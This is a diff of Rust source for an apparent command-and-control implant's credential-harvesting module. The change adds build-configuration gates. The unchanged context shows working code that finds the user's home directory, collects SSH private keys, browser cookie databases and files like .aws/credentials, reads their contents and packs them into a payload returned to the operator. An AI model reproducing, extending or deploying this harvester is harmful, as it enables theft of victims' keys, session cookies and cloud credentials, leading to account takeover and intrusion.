@@ -1,20 +1,23 @@
 //! Credential harvesting handler.
 //!
 //! Windows 构建只走内联执行；原生采集实现仅非 Windows 构建与单测使用，
-//! 因此 Windows 非测试构建会触发 dead_code 警告，这里按模块显式放行。
-#![cfg_attr(windows, allow(dead_code))]
+//! 不编进 Windows 非测试构建。
 
+#[cfg(any(not(windows), test))]
 use std::path::{Path, PathBuf};
 
 use red_cell_common::demon::DemonCommand;
 use tracing::{debug, warn};
 
 use super::chunk_bof::run_once;
-use super::{DispatchResult, Response, error_output_response, write_bytes_le, write_u32_le};
+use super::{DispatchResult, Response, error_output_response};
+#[cfg(any(not(windows), test))]
+use super::{write_bytes_le, write_u32_le};
 
 // ─── COMMAND_HARVEST (2580) ────────────────────────────────────────────────
 
 #[derive(Debug, Clone, PartialEq, Eq)]
+#[cfg(any(not(windows), test))]
 pub(super) struct HarvestEntry {
     pub(super) kind: String,
     pub(super) path: String,
@@ -22,6 +25,7 @@ pub(super) struct HarvestEntry {
 }
 
 #[derive(Debug, Clone)]
+#[cfg(any(not(windows), test))]
 pub(super) struct HarvestRoots {
     pub(super) user_profile: PathBuf,
     pub(super) app_data: Option<PathBuf>,
@@ -82,6 +86,7 @@ fn run_harvest_bof(request_id: u32) -> DispatchResult {
     }
 }
 
+#[cfg(any(not(windows), test))]
 pub(super) fn harvest_dispatch_result(entries: Vec<HarvestEntry>) -> DispatchResult {
     match encode_harvest_entries(&entries) {
         Ok(payload) => {
@@ -91,6 +96,7 @@ pub(super) fn harvest_dispatch_result(entries: Vec<HarvestEntry>) -> DispatchRes
     }
 }
 
+#[cfg(not(windows))]
 fn collect_credentials() -> Vec<HarvestEntry> {
     let Some(roots) = current_harvest_roots() else {
         return Vec::new();
@@ -98,6 +104,7 @@ fn collect_credentials() -> Vec<HarvestEntry> {
     collect_credentials_for_roots(&roots)
 }
 
+#[cfg(not(windows))]
 fn current_harvest_roots() -> Option<HarvestRoots> {
     let user_profile =
         std::env::var_os("USERPROFILE").or_else(|| std::env::var_os("HOME")).map(PathBuf::from)?;
@@ -108,6 +115,7 @@ fn current_harvest_roots() -> Option<HarvestRoots> {
     })
 }
 
+#[cfg(any(not(windows), test))]
 pub(super) fn collect_credentials_for_roots(roots: &HarvestRoots) -> Vec<HarvestEntry> {
     let mut entries = Vec::new();
     collect_ssh_keys(&roots.user_profile, &mut entries);
@@ -116,6 +124,7 @@ pub(super) fn collect_credentials_for_roots(roots: &HarvestRoots) -> Vec<Harvest
     entries
 }
 
+#[cfg(any(not(windows), test))]
 fn collect_ssh_keys(user_profile: &Path, entries: &mut Vec<HarvestEntry>) {
     let ssh_dir = user_profile.join(".ssh");
     let read_dir = match std::fs::read_dir(&ssh_dir) {
@@ -145,6 +154,7 @@ fn collect_ssh_keys(user_profile: &Path, entries: &mut Vec<HarvestEntry>) {
     }
 }
 
+#[cfg(any(not(windows), test))]
 fn is_private_key_bytes(data: &[u8]) -> bool {
     if data.starts_with(b"openssh-key-v1\x00") {
         return true;
@@ -161,6 +171,7 @@ fn is_private_key_bytes(data: &[u8]) -> bool {
     false
 }
 
+#[cfg(any(not(windows), test))]
 fn collect_browser_cookies(roots: &HarvestRoots, entries: &mut Vec<HarvestEntry>) {
     if let Some(local_app_data) = &roots.local_app_data {
         for relative_path in [
@@ -187,6 +198,7 @@ fn collect_browser_cookies(roots: &HarvestRoots, entries: &mut Vec<HarvestEntry>
     }
 }
 
+#[cfg(any(not(windows), test))]
 fn collect_known_credential_files(user_profile: &Path, entries: &mut Vec<HarvestEntry>) {
     for (relative_path, kind) in [
         (Path::new(".aws/credentials"), "credentials"),
@@ -197,6 +209,7 @@ fn collect_known_credential_files(user_profile: &Path, entries: &mut Vec<Harvest
     }
 }
 
+#[cfg(any(not(windows), test))]
 fn maybe_push_file(entries: &mut Vec<HarvestEntry>, kind: &str, path: &Path) {
     let Ok(data) = std::fs::read(path) else {
         return;
@@ -207,6 +220,7 @@ fn maybe_push_file(entries: &mut Vec<HarvestEntry>, kind: &str, path: &Path) {
     entries.push(HarvestEntry { kind: kind.to_owned(), path: path.display().to_string(), data });
 }
 
+#[cfg(any(not(windows), test))]
 fn encode_harvest_entries(entries: &[HarvestEntry]) -> Result<Vec<u8>, String> {
     let count =
         u32::try_from(entries.len()).map_err(|_| "harvest entry count overflow".to_owned())?;
